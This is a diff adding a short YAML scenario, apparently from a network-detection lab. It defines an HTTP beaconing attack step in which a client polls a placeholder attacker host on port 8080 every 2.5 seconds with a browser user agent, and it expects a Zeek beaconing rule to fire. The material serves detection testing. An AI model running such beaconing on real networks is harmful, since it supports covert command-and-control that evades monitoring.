@@ -1,0 +1,8 @@
+title: HTTP beaconing
+kind: attack
+technique: T1071.001
+description: The client checks in with the attacker every 2.5 seconds using ordinary-looking requests.
+source: client-01
+target: attacker
+command: [python3, /opt/lab/act.py, poll, "http://{attacker}:8080/status", "16", "2.5", "0.1", "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36"]
+expect: { suricata: [], zeek: ["Naseej::Beaconing"] }
